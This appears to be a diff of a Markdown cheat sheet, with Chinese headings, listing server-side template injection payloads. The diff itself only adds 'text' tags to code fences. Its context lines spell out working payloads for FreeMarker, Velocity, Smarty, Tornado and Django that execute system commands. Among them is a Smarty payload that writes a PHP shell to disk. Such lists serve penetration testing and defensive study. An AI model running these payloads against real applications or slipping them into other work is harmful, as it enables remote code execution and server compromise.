@@ -37,13 +37,13 @@ ${java.lang.Runtime.getRuntime().exec('id')}
 
 ### 命令执行
 
-```
+```text
 <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
 ```
 
 ## 3. Velocity
 
-```
+```text
 #set($x='')
 #set($rt=$x.class.forName('java.lang.Runtime'))
 $rt.getRuntime().exec('id')
@@ -51,7 +51,7 @@ $rt.getRuntime().exec('id')
 
 ## 4. Smarty
 
-```
+```text
 {php}system('id');{/php}
 {Smarty_Internal_Write_File::writeFile($SCRIPT_FILENAME,"<?php system('id');?>",self::clearCompileId())}
 ```
@@ -73,14 +73,14 @@ $rt.getRuntime().exec('id')
 
 ## 7. Tornado
 
-```
+```text
 {% import os %}
 {{ os.popen('id').read() }}
 ```
 
 ## 8. Django
 
-```
+```text
 {{ request }}
 {{ request.__class__.__mro__[2].__subclasses__() }}
 ```
